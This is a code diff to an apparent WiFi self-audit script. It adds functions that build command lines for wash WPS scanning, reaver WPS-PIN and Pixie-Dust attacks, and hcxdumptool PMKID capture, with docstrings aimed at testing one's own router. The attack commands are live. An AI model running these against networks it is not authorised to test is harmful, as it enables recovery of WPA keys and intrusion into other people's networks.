@@ -23,9 +23,40 @@ import sys
 REQUIRED_TOOLS = ["airmon-ng", "airodump-ng", "aireplay-ng"]
 
 
-def check_tools() -> list:
+def check_tools(tools=None) -> list:
     """Return the list of required tools that are MISSING from PATH."""
-    return [t for t in REQUIRED_TOOLS if shutil.which(t) is None]
+    return [t for t in (tools or REQUIRED_TOOLS) if shutil.which(t) is None]
+
+
+def build_scan_wps_command(interface: str) -> list:
+    """`wash` lists nearby APs and flags which have WPS enabled."""
+    return ["wash", "-i", interface]
+
+
+def build_wps_attack_command(interface: str, bssid: str, channel: str,
+                             pixie: bool = True) -> list:
+    """Reaver WPS-PIN / Pixie-Dust attack against your own router.
+
+    WPS is a separate weakness from the WiFi password: a vulnerable router
+    hands over the WPA key via an 8-digit PIN that is often brute-forceable
+    in hours (or seconds with Pixie Dust), no matter how strong your password.
+    If this succeeds against your AP, disable WPS.
+    """
+    cmd = ["reaver", "-i", interface, "-b", bssid, "-c", str(channel), "-vv"]
+    if pixie:
+        cmd += ["-K", "1"]  # Pixie-Dust mode
+    return cmd
+
+
+def build_pmkid_capture_command(interface: str, out_file: str) -> list:
+    """Clientless PMKID capture via hcxdumptool.
+
+    The PMKID attack pulls crackable material straight from the router's first
+    response -- no connected device and no deauth needed. It is often the
+    fastest way to get something to crack offline.
+    """
+    return ["hcxdumptool", "-i", interface, "-o", out_file,
+            "--enable_status=1"]
 
 
 def confirm_ownership(bssid: str, essid: str, assume_yes: bool = False) -> bool:
